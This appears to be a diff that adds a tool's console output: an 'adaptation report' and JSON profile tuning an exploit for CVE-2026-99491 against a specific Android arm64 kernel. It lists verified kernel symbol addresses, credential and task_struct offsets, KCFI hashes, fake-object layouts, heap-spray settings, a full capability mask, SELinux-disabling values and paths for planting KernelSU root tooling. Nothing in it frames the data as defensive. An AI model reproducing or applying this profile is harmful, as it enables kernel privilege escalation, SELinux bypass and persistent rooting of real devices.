@@ -1,0 +1,196 @@
+python.exe : [*] wrote E:\pico-box\build\firmware\out\profile.json
+所在位置 行:1 字符: 84
++ ...  $env:PATH; & 'E:\pico-box\build\venv\Scripts\python.exe' 'E:\pico-bo ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: ([*] wrote E:\pi...ut\profile.json:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+CVE-2026-99491 static adaptation report
+release: 6.12.58-android16-6-maybe-dirty-4k (user)
+vmlinux: E:\pico-box\build\firmware\out\vmlinux.elf
+btf    : E:\pico-box\build\firmware\out\btf.bin
+
+FIELD                          VALUE                STATUS      EVIDENCE
+mem_alloc_profiling            untagged             VERIFIED    from E:\pico-box\build\firmware\out\config
+SYM_UHID_WORKER                0xffffffc080ebae30   VERIFIED    symtab uhid_device_add_worker
+SYM_IHE_DEFAULT                0xffffffc080d599d8   VERIFIED    symtab input_handle_events_default
+SYM_INJECT_EVENT               0xffffffc080d54d1c   VERIFIED    symtab input_inject_event
+SYM_SELINUX_STATE              0xffffffc082c34c40   VERIFIED    symtab selinux_state
+SYM_INIT_CRED                  0xffffffc0825c3828   VERIFIED    symtab init_cred
+SYM_PER_CPU_OFFSET             0xffffffc08259b810   VERIFIED    symtab __per_cpu_offset
+SYM_RUNQUEUES                  0xffffffc082579e80   VERIFIED    symtab runqueues
+SYM_INPUT_DEV_LIST             0xffffffc082a0b968   VERIFIED    symtab input_dev_list
+_text                          0xffffffc080000000   VERIFIED    link base as expected
+cred_site_low21_all            0xffffffc08019e71c, 0xffffffc08019e894 INFO        all return sites in prepare_creds; the later entry is the allocation-profiling tagged variant
+cred_site_low21                0x19e71c             VERIFIED    prepare_creds+0x28 bl kmem_cache_alloc_noprof (untagged call)
+KCFI input_handle_events_default 0xb87c5ccb           VERIFIED    4 bytes before entry
+KCFI input_inject_event        0x76675260           VERIFIED    4 bytes before entry
+BTF uhid_device.head           4492                 VERIFIED    bits_offset/8
+BTF uhid_device.outq           4496                 VERIFIED    bits_offset/8
+BTF uhid_device.worker         9216                 VERIFIED    bits_offset/8
+BTF input_dev.id               24                   VERIFIED    bits_offset/8
+BTF input_dev.evbit            40                   VERIFIED    bits_offset/8
+BTF input_dev.absbit           152                  VERIFIED    bits_offset/8
+BTF input_dev.absinfo          328                  VERIFIED    bits_offset/8
+BTF input_dev.swbit            200                  VERIFIED    bits_offset/8
+BTF input_dev.event            480                  VERIFIED    bits_offset/8
+BTF input_dev.grab             488                  VERIFIED    bits_offset/8
+BTF input_dev.event_lock       496                  VERIFIED    bits_offset/8
+BTF input_dev.h_list           1472                 VERIFIED    bits_offset/8
+BTF input_dev.node             1488                 VERIFIED    bits_offset/8
+BTF input_dev.num_vals         1504                 VERIFIED    bits_offset/8
+BTF input_dev.max_vals         1508                 VERIFIED    bits_offset/8
+BTF input_dev.vals             1512                 VERIFIED    bits_offset/8
+BTF input_dev.timestamp        1528                 VERIFIED    bits_offset/8
+BTF input_dev.inhibited        1552                 VERIFIED    bits_offset/8
+BTF input_handle.dev           24                   VERIFIED    bits_offset/8
+BTF input_handle.handler       32                   VERIFIED    bits_offset/8
+BTF input_handle.handle_events 40                   VERIFIED    bits_offset/8
+BTF input_handler.event        8                    VERIFIED    bits_offset/8
+BTF selinux_state.enforcing    0                    VERIFIED    bits_offset/8
+BTF selinux_state.initialized  1                    VERIFIED    bits_offset/8
+BTF cred.uid                   8                    VERIFIED    bits_offset/8
+BTF cred.gid                   12                   VERIFIED    bits_offset/8
+BTF cred.euid                  24                   VERIFIED    bits_offset/8
+BTF cred.egid                  28                   VERIFIED    bits_offset/8
+BTF cred.securebits            40                   VERIFIED    bits_offset/8
+BTF cred.cap_inheritable       48                   VERIFIED    bits_offset/8
+BTF cred.cap_permitted         56                   VERIFIED    bits_offset/8
+BTF cred.cap_effective         64                   VERIFIED    bits_offset/8
+BTF cred.cap_bset              72                   VERIFIED    bits_offset/8
+BTF cred.security              128                  VERIFIED    bits_offset/8
+BTF cred.user                  136                  VERIFIED    bits_offset/8
+BTF cred.user_ns               144                  VERIFIED    bits_offset/8
+BTF wait_queue_head.head       8                    VERIFIED    bits_offset/8
+BTF rq.curr                    3344                 VERIFIED    bits_offset/8
+BTF rq.idle                    3360                 VERIFIED    bits_offset/8
+BTF task_struct.real_cred      2296                 VERIFIED    bits_offset/8
+BTF task_struct.cred           2304                 VERIFIED    bits_offset/8
+BTF task_struct.comm           2320                 VERIFIED    bits_offset/8
+BTF work_struct.func           24                   VERIFIED    bits_offset/8
+Size uhid_device               9248                 VERIFIED    sizeof(struct uhid_device)
+Size input_dev                 1592                 VERIFIED    sizeof(struct input_dev)
+Size input_handle              88                   VERIFIED    sizeof(struct input_handle)
+Size input_handler             128                  VERIFIED    sizeof(struct input_handler)
+Size cred                      184                  VERIFIED    sizeof(struct cred)
+Size wait_queue_head           24                   VERIFIED    sizeof(struct wait_queue_head)
+Size input_absinfo             24                   VERIFIED    sizeof(struct input_absinfo)
+cred_req                       0xb8                 VERIFIED    sizeof(struct cred), proposed CRED_REQ
+UHID_WAITQ_SELF                0x1178               VERIFIED    uhid_device.waitq + wait_queue_head.head
+fake_layout_fits               yes                  VERIFIED    input_handle 512+88=600<=640; input_handler 640+128=768<=800; input_dev 800+1592=2392<=2400
+UHID_INPUT_BUF_DATA_OFF        86                   VERIFIED    uhid_device.input_buf + uhid_input2_req.data
+UHID_WORKER_FUNC_OFF           9240                 VERIFIED    uhid_device.worker + work_struct.func
+UHID_SERIAL_READ_BASE_OFF      88                   VERIFIED    uhid_input2_req.data + report payload prefix
+CRED_RCU_OFF                   168                  VERIFIED    anonymous rcu member in struct cred
+CRED_RCU_SIZE                  16                   VERIFIED    sizeof(struct cred) - rcu offset
+cap_last_cap                   40                   VERIFIED    cap_last_cap variable
+cap_full_mask                  2199023255551        VERIFIED    all capabilities through cap_last_cap
+
+JSON profile (source of truth):
+{
+  "format": 1,
+  "cve": "CVE-2026-99491",
+  "release": "6.12.58-android16-6-maybe-dirty-4k",
+  "arch": "arm64",
+  "label": "adapted from 6.12.58-android16-6-maybe-dirty-4k",
+  "verified": 0,
+  "page_size": 4096,
+  "sym_uhid_worker": "0xffffffc080ebae30",
+  "sym_ihe_default": "0xffffffc080d599d8",
+  "sym_inject_event": "0xffffffc080d54d1c",
+  "sym_selinux_state": "0xffffffc082c34c40",
+  "sym_init_cred": "0xffffffc0825c3828",
+  "sym_per_cpu_offset": "0xffffffc08259b810",
+  "sym_runqueues": "0xffffffc082579e80",
+  "sym_input_dev_list": "0xffffffc082a0b968",
+  "cred_site_low21": 1697564,
+  "cred_req": 184,
+  "cred_bytes": 184,
+  "uhid_waitq_self": 4472,
+  "kcfi_handle_events": 3095157963,
+  "kcfi_handler_event": 1986482784,
+  "rq_off_curr": 3344,
+  "rq_off_idle": 3360,
+  "ts_off_cred": 2304,
+  "ts_off_real_cred": 2296,
+  "ts_off_comm": 2320,
+  "c_off_h": 512,
+  "c_off_p": 640,
+  "c_off_d": 800,
+  "c_off_e": 2400,
+  "c_off_scratch": 2560,
+  "c_off_fake": 3000,
+  "input_dev_size": 1592,
+  "input_handle_size": 88,
+  "cap_last_cap": 40,
+  "cap_full_mask": 2199023255551,
+  "uhid_input_buf_data_off": 86,
+  "uhid_waitq_head_off": 4492,
+  "uhid_outq_off": 4496,
+  "uhid_worker_off": 9216,
+  "uhid_worker_func_off": 9240,
+  "uhid_serial_read_base_off": 88,
+  "input_dev_evbit_off": 40,
+  "input_dev_swbit_off": 200,
+  "input_dev_grab_off": 488,
+  "input_dev_event_lock_off": 496,
+  "input_dev_num_vals_off": 1504,
+  "input_dev_max_vals_off": 1508,
+  "input_dev_vals_off": 1512,
+  "input_dev_absbit_off": 152,
+  "input_dev_absinfo_off": 328,
+  "input_dev_event_off": 480,
+  "input_dev_hlist_off": 1472,
+  "input_dev_inhibited_off": 1552,
+  "input_dev_id_off": 24,
+  "input_dev_node_off": 1488,
+  "absinfo_size": 24,
+  "input_handle_dev_off": 24,
+  "input_handle_handler_off": 32,
+  "input_handle_events_off": 40,
+  "input_handler_event_off": 8,
+  "cred_uid_off": 8,
+  "cred_euid_off": 24,
+  "cred_securebits_off": 40,
+  "cred_cap_permitted_off": 56,
+  "cred_cap_effective_off": 64,
+  "cred_cap_bset_off": 72,
+  "cred_security_off": 128,
+  "cred_user_off": 136,
+  "cred_user_ns_off": 144,
+  "cred_rcu_off": 168,
+  "cred_rcu_size": 16,
+  "selinux_enforcing_off": 0,
+  "selinux_initialized_off": 1,
+  "selinux_restore_value": 256,
+  "spray_pairs": 24,
+  "spray_len": 1664,
+  "spray_count": 4096,
+  "spray_spread_ms": 300,
+  "spray_burst_min": 512,
+  "spray_burst_step": 64,
+  "spray_wait_ms": 0,
+  "spray_hold_wait_ms": 10000,
+  "spray_fill": 64,
+  "spray_trigger_rounds": 4,
+  "spray_respray_rounds": 3,
+  "spray_cpu": 0,
+  "spray_skb_req": 2048,
+  "pm_binder_lib": "libbinder_ndk.so",
+  "pm_service": "package",
+  "pm_interface": "android.content.pm.IPackageManager",
+  "pm_txn_get_application_info": 9,
+  "pm_txn_get_package_info": 3,
+  "pm_user_id": 0,
+  "ksu_manager": "me.weishu.kernelsu",
+  "ksu_manager_apk_root": "/data/app",
+  "selinux_shell_domain": "u:r:shell:s0",
+  "ksu_workdir": "/data/local/tmp/cve99491",
+  "ksu_module_name": "kernelsu.ko",
+  "ksu_ksud_name": "ksud",
+  "ksu_ksud_path": "/data/adb/ksud",
+  "ksu_ksu_bin_dir": "/data/adb/ksu/bin",
+  "ksu_modules_dir": "/data/adb/modules",
+  "ksu_lib_subpath": "lib/arm64/libksud.so",
+  "ksu_lib_subpath_v8a": "lib/arm64-v8a/libksud.so"
+}
